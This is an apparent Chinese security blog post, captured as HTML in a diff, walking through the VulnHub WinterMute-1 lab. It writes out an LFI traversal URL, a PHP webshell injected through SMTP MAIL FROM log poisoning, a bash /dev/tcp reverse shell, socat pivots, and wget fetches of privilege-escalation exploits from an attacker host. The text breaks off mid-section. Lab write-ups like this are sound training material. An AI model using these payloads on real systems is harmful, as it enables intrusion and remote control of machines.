@@ -1,0 +1,443 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>VulnHub靶机渗透 - WinterMute-1 | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="1. 端口扫描与服务探测使用 Nmap 对目标靶机进行全端口激进扫描： 1nmap -p- -sV -Pn -T5 -v -A --script&#x3D;vuln 192.168.56.111     参数 含义 作用与分析    -p- 等同于 -p 1-65535 扫描全部 65535 个 TCP 端口，避免遗漏非标准端口   -sV 版本探测 识别服务名和版本号（如 Apache httpd 2.4">
+<meta property="og:type" content="article">
+<meta property="og:title" content="VulnHub靶机渗透 - WinterMute-1">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/10/24/vulnhub-wintermute-1/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="1. 端口扫描与服务探测使用 Nmap 对目标靶机进行全端口激进扫描： 1nmap -p- -sV -Pn -T5 -v -A --script&#x3D;vuln 192.168.56.111     参数 含义 作用与分析    -p- 等同于 -p 1-65535 扫描全部 65535 个 TCP 端口，避免遗漏非标准端口   -sV 版本探测 识别服务名和版本号（如 Apache httpd 2.4">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/09.webp">
+<meta property="article:published_time" content="2026-10-24T09:50:00.000Z">
+<meta property="article:modified_time" content="2026-10-24T09:51:25.388Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="VulnHub">
+<meta property="article:tag" content="WP">
+<meta property="article:tag" content="内网穿透">
+<meta property="article:tag" content="提权">
+<meta property="article:tag" content="靶机渗透">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/09.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "VulnHub靶机渗透 - WinterMute-1",
+  "url": "https://benbenbendang.github.io/2026/10/24/vulnhub-wintermute-1/",
+  "image": "https://benbenbendang.github.io/img/bj/09.webp",
+  "datePublished": "2026-10-24T09:50:00.000Z",
+  "dateModified": "2026-10-24T09:51:25.388Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/10/24/vulnhub-wintermute-1/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'VulnHub靶机渗透 - WinterMute-1',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/09.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">VulnHub靶机渗透 - WinterMute-1</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">VulnHub靶机渗透 - WinterMute-1</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-10-24T09:50:00.000Z" title="发表于 2026-10-24 17:50:00">2026-10-24</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-10-24T09:51:25.388Z" title="更新于 2026-10-24 17:51:25">2026-10-24</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="1-端口扫描与服务探测"><a href="#1-端口扫描与服务探测" class="headerlink" title="1. 端口扫描与服务探测"></a>1. 端口扫描与服务探测</h2><p>使用 Nmap 对目标靶机进行全端口激进扫描：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nmap -p- -sV -Pn -T5 -v -A --script=vuln 192.168.56.111</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th align="left">参数</th>
+<th align="left">含义</th>
+<th align="left">作用与分析</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>-p-</code></td>
+<td align="left">等同于 <code>-p 1-65535</code></td>
+<td align="left">扫描<strong>全部 65535 个 TCP 端口</strong>，避免遗漏非标准端口</td>
+</tr>
+<tr>
+<td align="left"><code>-sV</code></td>
+<td align="left">版本探测</td>
+<td align="left">识别服务名和版本号（如 <code>Apache httpd 2.4.25</code>），作为查找 CVE 的依据</td>
+</tr>
+<tr>
+<td align="left"><code>-Pn</code></td>
+<td align="left">跳过主机发现</td>
+<td align="left">直接假定目标存活，防止目标丢弃 ICMP 导致误判</td>
+</tr>
+<tr>
+<td align="left"><code>-T5</code></td>
+<td align="left">激进时间模板</td>
+<td align="left">最激进的超时配置，速度极快</td>
+</tr>
+<tr>
+<td align="left"><code>-v</code></td>
+<td align="left">详细模式</td>
+<td align="left">实时输出发现的端口与扫描进度</td>
+</tr>
+<tr>
+<td align="left"><code>-A</code></td>
+<td align="left">综合扫描</td>
+<td align="left">包含操作系统指纹、版本探测、默认 NSE 脚本和路由追踪</td>
+</tr>
+<tr>
+<td align="left"><code>--script=vuln</code></td>
+<td align="left">运行 NSE 漏洞脚本</td>
+<td align="left">运行 <code>vuln</code> 分类的全部脚本，探测常见已知漏洞</td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="2-Web-枚举与敏感路径发现"><a href="#2-Web-枚举与敏感路径发现" class="headerlink" title="2. Web 枚举与敏感路径发现"></a>2. Web 枚举与敏感路径发现</h2><p>首先访问 80 端口页面：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/jYl3/image-20261024142447025.png" alt="image-20261024142447025"></p>
+<p>接着访问 3000 端口服务：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Fz4t/image-20261024142500714.png" alt="image-20261024142500714"></p>
+<p>页面提示 admin 登录：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Zr9y/image-20261024142515226.png" alt="image-20261024142515226"></p>
+<p>点击跟随指引：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/rBt6/image-20261024142529819.png" alt="image-20261024142529819"></p>
+<p>获取到了 80 端口下的路径提示：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/q2Cm/image-20261024142544433.png" alt="image-20261024142544433"></p>
+<p>访问该路径并提交参数查看响应：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/zs9Y/image-20261024142603785.png" alt="image-20261024142603785"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/oI9x/image-20261024142631107.png" alt="image-20261024142631107"></p>
+<p>这里存在明显的文件包含（LFI）与目录穿越特征。</p>
+<hr>
+<h2 id="3-SMTP-日志投毒与本地文件包含（LFI）"><a href="#3-SMTP-日志投毒与本地文件包含（LFI）" class="headerlink" title="3. SMTP 日志投毒与本地文件包含（LFI）"></a>3. SMTP 日志投毒与本地文件包含（LFI）</h2><p>发现 25 端口运行的是 <strong>Postfix</strong> SMTP 邮件服务，尝试通过包含邮件日志测试：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.197.144/turing-bolo/bolo.php?bolo=../../../../var/log/mail</span><br></pre></td></tr></table></figure>
+
+<p>成功读取到了 <code>/var/log/mail</code> 日志文件内容：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/i9St/image-20261024142859846.png" alt="image-20261024142859846"></p>
+<p>接下来通过 SMTP 日志投毒，将恶意 PHP 代码注入日志中，结合 LFI 实现命令执行。</p>
+<p>查看端口连接状态并交互投毒：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nc -nv 192.168.197.144 25</span><br></pre></td></tr></table></figure>
+
+<p>投毒交互过程：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">HELO x</span><br><span class="line">MAIL FROM: &quot;x &lt;?php echo shell_exec($_GET[&#x27;cmd&#x27;]);?&gt;&quot;</span><br><span class="line">RCPT TO: root</span><br><span class="line">DATA</span><br><span class="line">test</span><br><span class="line">.</span><br><span class="line">QUIT</span><br></pre></td></tr></table></figure>
+
+<h3 id="SMTP-协议交互解析"><a href="#SMTP-协议交互解析" class="headerlink" title="SMTP 协议交互解析"></a>SMTP 协议交互解析</h3><table>
+<thead>
+<tr>
+<th align="left">输入命令</th>
+<th align="left">含义</th>
+<th align="left">服务端响应</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>HELO x</code></td>
+<td align="left">握手自我介绍</td>
+<td align="left"><code>250</code> 接受，可以继续</td>
+</tr>
+<tr>
+<td align="left"><code>MAIL FROM: &quot;x &lt;?php ... ?&gt;&quot;</code></td>
+<td align="left"><strong>信封发件人</strong></td>
+<td align="left"><code>250</code> 接受，记下发件人（原样写入日志）</td>
+</tr>
+<tr>
+<td align="left"><code>RCPT TO: root</code></td>
+<td align="left">信封收件人</td>
+<td align="left"><code>250</code> 接受，准备投递</td>
+</tr>
+<tr>
+<td align="left"><code>DATA</code></td>
+<td align="left">开始编写正文</td>
+<td align="left"><code>354</code> 开始输入，以单行 <code>.</code> 结束</td>
+</tr>
+<tr>
+<td align="left"><code>test</code></td>
+<td align="left">邮件正文</td>
+<td align="left">无回显</td>
+</tr>
+<tr>
+<td align="left"><code>.</code></td>
+<td align="left">正文结束标记</td>
+<td align="left"><code>250 Ok: queued</code> 入队成功</td>
+</tr>
+<tr>
+<td align="left"><code>QUIT</code></td>
+<td align="left">结束会话</td>
+<td align="left"><code>221 Bye</code></td>
+</tr>
+</tbody></table>
+<p>Postfix 会将信封发件人原样记录在日志中：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Oct 24 14:35:12 straylight postfix/qmgr[785]: 629AC537F: from=&lt;x &lt;?php echo shell_exec($_GET[&#x27;cmd&#x27;]);?&gt;@straylight&gt;, ...</span><br></pre></td></tr></table></figure>
+
+<p>验证代码是否注入成功并执行命令：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -s <span class="string">&quot;http://192.168.197.144/turing-bolo/bolo.php?bolo=../../../../var/log/mail&amp;cmd=id&quot;</span> | grep <span class="string">&#x27;uid=&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/ht6K/image-20261024151345625.png" alt="image-20261024151345625"></p>
+<p>成功执行后反弹 Shell：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/L8vv/image-20261024151428097.png" alt="image-20261024151428097"></p>
+<hr>
+<h2 id="4-第一阶段提权（Straylight-靶机）"><a href="#4-第一阶段提权（Straylight-靶机）" class="headerlink" title="4. 第一阶段提权（Straylight 靶机）"></a>4. 第一阶段提权（Straylight 靶机）</h2><p>获取目标靶机基础信息：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">id</span>; hostname</span><br><span class="line"><span class="built_in">uname</span> -a</span><br><span class="line"><span class="built_in">cat</span> /etc/os-release | <span class="built_in">head</span> -3</span><br></pre></td></tr></table></figure>
+
+<p>检查 SUID 提权路径：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">find / -perm -4000 -<span class="built_in">type</span> f 2&gt;/dev/null</span><br><span class="line">find / -perm -2000 -<span class="built_in">type</span> f 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+
+<p>检查计划任务与运行环境：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cat</span> /etc/crontab 2&gt;/dev/null</span><br><span class="line"><span class="built_in">ls</span> -la /etc/cron.d /etc/cron.hourly /etc/cron.daily 2&gt;/dev/null</span><br><span class="line"><span class="built_in">ls</span> -la /home /opt /srv 2&gt;/dev/null</span><br><span class="line">ps aux | <span class="built_in">head</span> -25</span><br></pre></td></tr></table></figure>
+
+<p>发现存在具有 SUID 权限的 <code>/bin/screen-4.5.0</code>，在 Kali 中使用 Searchsploit 检索漏洞：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/0taR/image-20261024152354728.png" alt="image-20261024152354728"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/mI1v/image-20261024152411602.png" alt="image-20261024152411602"></p>
+<p>下载利用脚本 POC：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wget http://192.168.197.142:8888/41154.sh -O /tmp/41154.sh</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Hb5r/image-20261024153407376.png" alt="image-20261024153407376"></p>
+<p>生成完整交互式 PTY Shell：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 -c <span class="string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/6rcM/image-20261024153435770.png" alt="image-20261024153435770"></p>
+<p>执行提权脚本：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Zq2e/image-20261024153606802.png" alt="image-20261024153606802"></p>
+<p>查看第一阶段 Flag：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/po7G/image-20261024153759398.png" alt="image-20261024153759398"></p>
+<p>查看提示文本 note.txt：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/pl2N/image-20261024154105251.png" alt="image-20261024154105251"></p>
+<hr>
+<h2 id="5-内网横向移动与端口转发"><a href="#5-内网横向移动与端口转发" class="headerlink" title="5. 内网横向移动与端口转发"></a>5. 内网横向移动与端口转发</h2><p>上传 fscan 扫描内网网段：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">./fscan -h 192.168.40.0/24 -np -nobr -nopoc -o /tmp/fscan_out.txt</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><strong>参数说明</strong>：<code>-np</code> 跳过 ping 直接扫；<code>-nobr</code> 关闭弱口令爆破；<code>-nopoc</code> 关闭漏洞 POC；<code>-o</code> 输出结果到文件。</p>
+</blockquote>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/H3gt/image-20261024154751165.png" alt="image-20261024154751165"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Txj2/image-20261024155424063.png" alt="image-20261024155424063"></p>
+<p>扫描发现内网主机 <code>192.168.40.130</code> 开放了 <code>8080: Apache Tomcat/9.0.0.M26</code>。</p>
+<p>使用 socat 进行端口转发：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/8eAo/image-20261024160249314.png" alt="image-20261024160249314"></p>
+<p>在本地浏览器访问映射后的地址：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.197.144:8080/struts2_2.3.15.1-showcase/showcase.jsp</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/pD2q/image-20261024160451159.png" alt="image-20261024160451159"></p>
+<p>确认目标为 <strong>Struts2</strong> 架构：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/qk7W/image-20261024162001813.png" alt="image-20261024162001813"></p>
+<p>构建内网反向连接拓扑：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Neuromancer ──► 192.168.40.131:6666 (Straylight) ──socat──► 192.168.197.142:6666 (Kali)</span><br></pre></td></tr></table></figure>
+
+<p>在 Straylight 上通过 socat 把反弹端口映射给 Kali：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">nohup</span> socat TCP-LISTEN:6666,fork,reuseaddr TCP:192.168.197.142:6666 &gt;/dev/null 2&gt;&amp;1 &amp;</span><br></pre></td></tr></table></figure>
+
+<p>Kali 监听 6666 端口：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/7ikE/image-20261024162352489.png" alt="image-20261024162352489"></p>
+<p>目标机执行反弹 Shell 命令：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bash -i &gt;&amp; /dev/tcp/192.168.40.131/6666 0&gt;&amp;1</span><br></pre></td></tr></table></figure>
+
+<p>成功接收 Shell：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/h8Qy/image-20261024162332079.png" alt="image-20261024162332079"></p>
+<hr>
+<h2 id="6-内核提权与最终夺旗"><a href="#6-内核提权与最终夺旗" class="headerlink" title="6. 内核提权与最终夺旗"></a>6. 内核提权与最终夺旗</h2><p>查看目标 Linux 内核版本：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/images/vulnhub-wintermute-1/image-20261024163103993.png" alt="image-20261024163103993"></p>
+<p>检索对应版本的内核提权漏洞：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/z7tF/image-20261024163140198.png" alt="image-20261024163140198"></p>
+<p>进行 GCC 编译：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/Sb4r/image-20261024163232250.png" alt="image-20261024163232250"></p>
+<p>在中间跳板机上开启端口转发通道，便于内网靶机拉取编译文件：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">nohup</span> socat TCP-LISTEN:1234,fork,reuseaddr TCP:192.168.197.142:1234 &gt;/dev/null 2&gt;&amp;1 &amp;</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/q6bW/image-20261024163554403.png" alt="image-20261024163554403"></p>
+<p>内网机器拉取二进制：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">wget http://192.168.40.131:1234/44298 -O /tmp/44298</span><br></pre></td></tr></table></figure>
+
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/tZ9u/image-20261024164011734.png" alt="image-20261024164011734"></p>
+<p>运行遇到权限与环境阻碍：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/On0z/image-20261024164311778.png" alt="image-20261024164311778"></p>
+<p>升级 Shell 并排查：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 -c <span class="string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>换用 45010 漏洞版本：</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/yW3i/image-20261024165401615.png" alt="image-20261024165401615"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/4tEg/image-20261024165522246.png" alt="image-20261024165522246"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://files.seeusercontent.com/2026/10/24/n1Ti/image-20261024165827796.png" alt="image-20261024165827796"></p>
+<h3 id="内核-4-4-检查属性与补丁修复"><a href="#内核-4-4-检查属性与补丁修复" class="headerlink" title="内核 4.4 检查属性与补丁修复"></a>内核 4.4 检查属性与补丁修复</h3><p>Linux 内核 4.4 在命令入口处存在 <code>CHECK_ATTR</code> 宏：</p>
